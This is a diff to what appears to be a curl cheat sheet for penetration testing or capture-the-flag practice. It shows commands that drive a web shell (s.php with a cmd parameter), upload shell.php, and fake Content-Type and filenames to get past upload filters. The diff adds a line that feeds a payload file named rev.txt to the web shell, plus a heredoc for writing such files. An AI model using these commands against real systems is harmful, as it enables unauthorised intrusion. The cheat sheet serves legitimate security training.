@@ -30,6 +30,7 @@ curl -X POST -d 'user=a&pass=b' $URL/login
 curl -X POST -H 'Content-Type: application/json' -d '{"user":"a"}' $URL/api/login
 curl -i $URL/api/export -H 'X-Api-Key: KEY' -H 'Content-Type: application/json' -d '{"format":"csv"}'  # -d implies POST
 curl -G $URL/s.php --data-urlencode 'cmd=ls -la /'       # GET param, spaces/symbols encoded for you
+curl -G $URL/s.php --data-urlencode 'cmd@rev.txt'        # same, value read from a LOCAL file (no quoting fights)
 curl -s $URL/login | grep -iE '<form|<input'             # method, action and field names before posting
 ```
 
@@ -42,6 +43,14 @@ curl -H 'Host: admin.target.local' $URL  # switch vhost
 curl -k -o loot.zip $URL/backup.zip   # download to a file (-O keeps the remote name)
 curl -F 'file=@shell.php' -b 'session=abc' $URL/upload   # multipart upload; "file" = the <input type=file name=...>
 curl -F 'file=@s.pht;type=image/gif;filename=x.pht' $URL/upload  # lie about Content-Type / filename
+```
+
+Writing a payload file with quotes, `$`, `<`, `>` inside (heredoc; quoted `'EOF'` = copy as-is):
+
+```bash
+cat > rev.txt <<'EOF'
+...anything, copied literally...
+EOF
 ```
 
 URL anatomy: `/path?param1=a&param2=b`. Before `?` = path, after = parameters, `&` joins them.
